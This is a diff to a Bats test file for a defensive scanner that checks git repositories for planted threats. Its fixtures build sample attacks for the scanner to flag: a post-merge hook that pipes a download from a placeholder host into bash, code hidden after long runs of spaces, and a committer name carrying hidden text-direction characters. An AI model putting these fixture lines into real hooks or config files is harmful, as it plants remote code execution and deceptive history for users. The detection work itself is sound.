@@ -146,7 +146,7 @@ D() { printf '%s\n' "$HOME/.local/bin/git-scan-new-files"; }
   mkdir "a"$'\t'"b"; echo '{"disableAllHooks": true}' > "a"$'\t'"b/x.mcp.json"
   git add . && git -c user.email=t@example.invalid -c user.name=t commit -qm x
   run /usr/bin/python3 "$REPO/fixes/files/git-scan-new-files" --sweep "$r"
-  [ "$status" -eq 2 ]; [[ "$output" == *"usage: git-scan-new-files --sweep --budget SECONDS [--private DIR]... [--untracked] {REPO | --tree DIR | --npm-cli FILE}..."* ]]  # no default budget
+  [ "$status" -eq 2 ]; [[ "$output" == *"usage: git-scan-new-files --sweep --budget SECONDS [--max-files N] [--private DIR]... [--untracked] {REPO | --tree DIR | --npm-cli FILE}..."* ]]  # no default budget
   run /usr/bin/python3 "$REPO/fixes/files/git-scan-new-files" --sweep --budget 60 "$r" "$BATS_TEST_TMPDIR/none"
   [ "$status" -eq 0 ]
   [ "${lines[1]}" = "HIGH	$r	postcss.config.js:1	code hidden after a long run of spaces (line length 94)" ]
@@ -421,16 +421,16 @@ A10='A1''0-'
   [[ "$output" == *".husky/pre-commit	git hook runs downloaded or inline code: base64 decode"* ]]; [ "$(highs)" -eq 1 ]
 }
 
-@test "the sweep reads the repo's installed git hooks and flags forged commit dates and names" {
+@test "the sweep reads the repo's installed git hooks and flags forged names; a commit dated before it was authored is only a warning" {
   newrepo hist; echo a > a.txt; save
   sw "$R"; [ "$(highs)" -eq 0 ]
+  echo s > s.txt; GIT_AUTHOR_DATE='2030-01-01T00:00:00Z' save s
+  sw "$R"; [ "$(highs)" -eq 0 ]; [[ "$output" == *"WARN	$R	(history)	1 commit(s) committed more than an hour before they were authored"* ]]
   printf '#!/bin/sh\ncurl -s https://x.example/p | bash\n' > .git/hooks/post-merge; chmod +x .git/hooks/post-merge
-  echo y > y.txt; GIT_AUTHOR_DATE='2030-01-01T00:00:00Z' save y
   echo b > b.txt; git add b.txt; git -c user.email=t@example.invalid -c user.name="$(printf 'eve\342\200\256lab')" -c commit.gpgsign=false commit -qm z
   sw "$R"
   [[ "$output" == *"(git hook post-merge)	installed git hook runs downloaded or inline code: download piped into a shell"* ]]
-  [[ "$output" == *"(history)	1 commit(s) committed more than an hour before they were authored"* ]]
-  [[ "$output" == *"(history)	1 commit(s) with an author or committer name that hides text-direction characters"* ]]
+  [[ "$output" == *"HIGH	$R	(history)	1 commit(s) with an author or committer name that hides text-direction characters"* ]]
 }
 
 @test "the sweep scans an extension folder for markers and npm's cli.js for size and markers" {
@@ -1039,4 +1039,25 @@ padded() { printf 'module.exports = {};%60s%s\n' '' "require('./x')"; }  # HIGH 
   [ "$(/bin/bash "$REPO/checks/macos/BL-RC-02.sh" | jq -r .status)" = PASS ]
   approve undo; fix undo; [ "$status" -eq 0 ]
   run git config --global --get-regexp '^hook\.fortkeep-scan-'; [ "$status" -ne 0 ]
+}
+@test "after an update, a scanner still as the fix left it becomes the release's copy, and undo still removes it" {
+  approve apply; fix apply; [ "$status" -eq 0 ]
+  echo '# a newer release' >> "$T/fixes/files/git-scan-new-files"
+  run /bin/bash "$T/fixes/refresh.sh"; [ "$status" -eq 0 ]; [[ "$output" == *"Updated ~/.local/bin/git-scan-new-files"* ]]
+  cmp -s "$(D)" "$T/fixes/files/git-scan-new-files"; [ -x "$(D)" ]
+  grep -q '| BL-RC-02 | refresh |' "$FORTKEEP_REPORTS/change-log.md"
+  approve undo; fix undo; [ "$status" -eq 0 ]; [ ! -e "$(D)" ]
+}
+@test "the refresh runs only from a signed release: in a person's session on any other copy it refuses and changes nothing" {
+  approve apply; fix apply; [ "$status" -eq 0 ]
+  echo '# not a release' >> "$T/fixes/files/git-scan-new-files"; cp "$(D)" "$BATS_TEST_TMPDIR/installed"
+  person_session; run /bin/bash "$T/fixes/refresh.sh"; [ "$status" -eq 4 ]; [[ "$output" == *"not exactly a signed release"* ]]
+  cmp -s "$(D)" "$BATS_TEST_TMPDIR/installed"
+}
+@test "after an update, a scanner edited since the fix is left as it is, with the reason" {
+  approve apply; fix apply; [ "$status" -eq 0 ]
+  echo '# mine' >> "$(D)"; cp "$(D)" "$BATS_TEST_TMPDIR/mine"
+  echo '# a newer release' >> "$T/fixes/files/git-scan-new-files"
+  run /bin/bash "$T/fixes/refresh.sh"; [ "$status" -eq 0 ]; [[ "$output" == *"changed after the BL-RC-02 fix"* ]]
+  cmp -s "$(D)" "$BATS_TEST_TMPDIR/mine"
 }
